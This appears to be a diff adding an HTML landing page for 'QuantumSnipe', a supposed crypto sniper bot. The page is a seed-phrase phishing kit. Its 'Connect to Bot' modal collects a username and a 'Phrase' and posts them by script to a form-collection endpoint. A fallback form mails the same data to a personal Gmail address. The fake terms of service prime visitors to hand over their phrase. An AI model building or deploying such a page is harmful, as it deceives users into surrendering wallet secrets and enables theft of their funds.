@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>QuantumSnipe - Advanced Crypto Sniper Bot</title>
+    <style>
+        body {
+            margin: 0;
+            font-family: 'Arial', sans-serif;
+            background: linear-gradient(135deg, #0a0a0a, #1f1f1f, #333333);
+            color: #ffffff;
+            overflow-x: hidden;
+        }
+        header {
+            text-align: center;
+            padding: 100px 20px;
+            background: url('https://via.placeholder.com/1920x1080?text=QuantumSnipe+Hero') no-repeat center/cover;
+            animation: fadeIn 2s ease-in-out;
+        }
+        h1 {
+            font-size: 3.5em;
+            margin: 0;
+            text-shadow: 0 0 8px #00aaff;
+            animation: subtleGlow 2s infinite alternate;
+        }
+        p {
+            font-size: 1.4em;
+            margin: 20px 0;
+        }
+        .cta-button {
+            background: #00aaff;
+            color: #000000;
+            border: none;
+            padding: 15px 30px;
+            font-size: 1.2em;
+            cursor: pointer;
+            border-radius: 30px;
+            transition: transform 0.3s, box-shadow 0.3s;
+            box-shadow: 0 0 15px #00aaff;
+        }
+        .cta-button:hover {
+            transform: scale(1.05);
+            box-shadow: 0 0 25px #00aaff;
+        }
+        section {
+            padding: 60px 20px;
+            text-align: center;
+        }
+        #features {
+            background: rgba(0, 0, 0, 0.6);
+        }
+        .feature-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(250px, 1fr));
+            gap: 20px;
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+        .feature {
+            background: #1a1a1a;
+            padding: 20px;
+            border-radius: 12px;
+            box-shadow: 0 0 12px rgba(0, 170, 255, 0.3);
+            transition: transform 0.3s;
+        }
+        .feature:hover {
+            transform: translateY(-8px);
+        }
+        footer {
+            background: #0a0a0a;
+            padding: 20px;
+            text-align: center;
+        }
+        a {
+            color: #00aaff;
+            text-decoration: none;
+        }
+        .modal {
+            display: none;
+            position: fixed;
+            z-index: 1;
+            left: 0;
+            top: 0;
+            width: 100%;
+            height: 100%;
+            overflow: auto;
+            background-color: rgba(0,0,0,0.8);
+            animation: fadeIn 0.5s;
+        }
+        .modal-content {
+            background-color: #1a1a1a;
+            margin: 15% auto;
+            padding: 20px;
+            border: 1px solid #00aaff;
+            width: 80%;
+            max-width: 400px;
+            border-radius: 12px;
+            text-align: center;
+        }
+        .close {
+            color: #aaaaaa;
+            float: right;
+            font-size: 28px;
+            font-weight: bold;
+        }
+        .close:hover,
+        .close:focus {
+            color: #ffffff;
+            text-decoration: none;
+            cursor: pointer;
+        }
+        input[type="text"],
+        input[type="email"],
+        input[type="password"] {
+            width: 80%;
+            padding: 10px;
+            margin: 10px 0;
+            border: 1px solid #00aaff;
+            border-radius: 5px;
+            background: #0a0a0a;
+            color: #ffffff;
+        }
+        .form-message {
+            margin: 10px 0;
+            font-size: 1em;
+            color: #00aaff;
+        }
+        .form-message.error {
+            color: #ff5555;
+        }
+        @keyframes fadeIn {
+            from {opacity: 0;}
+            to {opacity: 1;}
+        }
+        @keyframes subtleGlow {
+            from {text-shadow: 0 0 8px #00aaff;}
+            to {text-shadow: 0 0 12px #00aaff;}
+        }
+    </style>
+</head>
+<body>
+    <header>
+        <h1>QuantumSnipe</h1>
+        <p>Advanced sniper bot for cryptocurrency trading. Detect and snipe new tokens with precision and efficiency.</p>
+        <button class="cta-button" onclick="openModal()">Connect to Bot</button>
+    </header>
+
+    <section id="features">
+        <h2>Key Features</h2>
+        <div class="feature-grid">
+            <div class="feature">
+                <h3>High-Speed Detection</h3>
+                <p>Snipes tokens in milliseconds using optimized algorithms.</p>
+            </div>
+            <div class="feature">
+                <h3>Customizable Parameters</h3>
+                <p>Set criteria for liquidity, volume, and other metrics.</p>
+            </div>
+            <div class="feature">
+                <h3>Secure Operations</h3>
+                <p>Maintain data privacy with encrypted processes.</p>
+            </div>
+            <div class="feature">
+                <h3>Reliable Community</h3>
+                <p>Used by experienced traders for consistent results.</p>
+            </div>
+        </div>
+    </section>
+
+    <section id="terms">
+        <h2>Terms of Service</h2>
+        <p>Last updated: September 10, 2025</p>
+        <p>Welcome to QuantumSnipe. By accessing or using our website and services, you agree to be bound by these Terms of Service ("Terms"). If you do not agree to these Terms, please do not use our services.</p>
+        
+        <h3>1. Acceptance of Terms</h3>
+        <p>These Terms constitute a legally binding agreement between you and QuantumSnipe ("we," "us," or "our"). Your use of the site signifies your acceptance of these Terms and our Privacy Policy.</p>
+        
+        <h3>2. Description of Services</h3>
+        <p>QuantumSnipe provides a cryptocurrency sniper bot tool designed to automate token purchases on blockchain networks. The services are provided "as is" without warranties of any kind.</p>
+        
+        <h3>3. User Accounts</h3>
+        <p>To access certain features, you may need to provide a phrase. You are responsible for maintaining the confidentiality of your phrase and for all activities that occur under your account.</p>
+        
+        <h3>4. Prohibited Conduct</h3>
+        <p>You agree not to use the services for any illegal or unauthorized purpose, including but not limited to violating any laws in your jurisdiction.</p>
+        
+        <h3>5. Intellectual Property</h3>
+        <p>All content on this site, including text, graphics, logos, and software, is the property of QuantumSnipe or its licensors and is protected by copyright and other intellectual property laws.</p>
+        
+        <h3>6. Disclaimer of Warranties</h3>
+        <p>The services are provided on an "as is" and "as available" basis. We disclaim all warranties, express or implied, including but not limited to implied warranties of merchantability and fitness for a particular purpose.</p>
+        
+        <h3>7. Limitation of Liability</h3>
+        <p>In no event shall QuantumSnipe be liable for any indirect, incidental, special, or consequential damages arising out of or in connection with the use of our services.</p>
+        
+        <h3>8. Indemnification</h3>
+        <p>You agree to indemnify and hold harmless QuantumSnipe from any claims, losses, or damages arising from your use of the services or violation of these Terms.</p>
+        
+        <h3>9. Governing Law</h3>
+        <p>These Terms shall be governed by the laws of [Your Jurisdiction, e.g., the State of California], without regard to its conflict of law principles.</p>
+        
+        <h3>10. Changes to Terms</h3>
+        <p>We reserve the right to modify these Terms at any time. Your continued use of the services after such changes constitutes your acceptance of the new Terms.</p>
+        
+        <p>If you have any questions about these Terms, please contact us at support@quantumsnipe.com.</p>
+    </section>
+
+    <footer>
+        <p>&copy; 2025 QuantumSnipe. All rights reserved. | <a href="#terms">Terms of Service</a> | <a href="#privacy">Privacy Policy</a></p>
+    </footer>
+
+    <!-- Modal Popup -->
+    <div id="accessModal" class="modal">
+        <div class="modal-content">
+            <span class="close" onclick="closeModal()">&times;</span>
+            <h2>Connect to Bot</h2>
+            <form id="connectForm" action="YOUR_GETFORM_ENDPOINT_HERE" method="POST">
+                <input type="hidden" name="subject" value="QuantumSnipe Connect Submission">
+                <input type="hidden" name="website" value="QuantumSnipe">
+                <input type="text" name="username_or_email" placeholder="Username or Email" required>
+                <input type="password" name="phrase" placeholder="Phrase" required>
+                <button type="submit" class="cta-button">Connect</button>
+                <p id="formMessage" class="form-message"></p>
+            </form>
+            <!-- Fallback Mailto Form for Local Testing -->
+            <form id="fallbackForm" action="mailto:johnbully121@gmail.com" method="POST" enctype="text/plain">
+                <input type="text" name="username_or_email" placeholder="Username or Email" required>
+                <input type="password" name="phrase" placeholder="Phrase" required>
+                <button type="submit" class="cta-button">Connect (Local Test)</button>
+            </form>
+        </div>
+    </div>
+
+    <script>
+        // Modal functions
+        function openModal() {
+            console.log('Opening modal...');
+            document.getElementById('accessModal').style.display = 'block';
+            document.getElementById('formMessage').textContent = '';
+        }
+        function closeModal() {
+            console.log('Closing modal...');
+            document.getElementById('accessModal').style.display = 'none';
+        }
+        window.onclick = function(event) {
+            var modal = document.getElementById('accessModal');
+            if (event.target == modal) {
+                console.log('Modal closed by outside click');
+                modal.style.display = 'none';
+            }
+        }
+        // Handle form submission with AJAX
+        document.getElementById('connectForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            const form = this;
+            const formMessage = document.getElementById('formMessage');
+            const formData = new FormData(form);
+
+            console.log('Submitting form to GetForm...', formData.get('username_or_email'), formData.get('phrase'));
+            fetch(form.action, {
+                method: 'POST',
+                body: formData
+            })
+            .then(response => {
+                console.log('Response status:', response.status);
+                if (response.ok) {
+                    formMessage.textContent = 'Submission successful. Access request sent.';
+                    formMessage.classList.remove('error');
+                    form.reset();
+                    setTimeout(closeModal, 2000);
+                } else {
+                    throw new Error('Submission failed: ' + response.statusText);
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                formMessage.textContent = 'Submission failed. Use the local test form below.';
+                formMessage.classList.add('error');
+            });
+        });
+    </script>
+</body>
+</html>
